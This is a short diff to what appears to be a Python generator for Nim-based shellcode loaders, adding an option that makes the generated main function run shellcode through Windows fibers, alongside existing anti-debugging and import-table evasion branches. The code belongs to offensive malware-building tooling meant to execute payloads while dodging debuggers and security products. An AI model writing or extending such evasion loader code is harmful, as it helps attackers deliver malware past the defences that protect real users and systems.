@@ -44,6 +44,10 @@ def generate_main_function(evasion_options,encryption_options):
                 "    quit(0)",
                 "  discard check_debbuging()"
                 ])
+    if evasion_options["fiber"]:
+        main.extend([
+            "  fiber_execute_shellcode()"
+        ])
   
     if evasion_options["iat"] and not evasion_options["dll"]:
         main.extend([
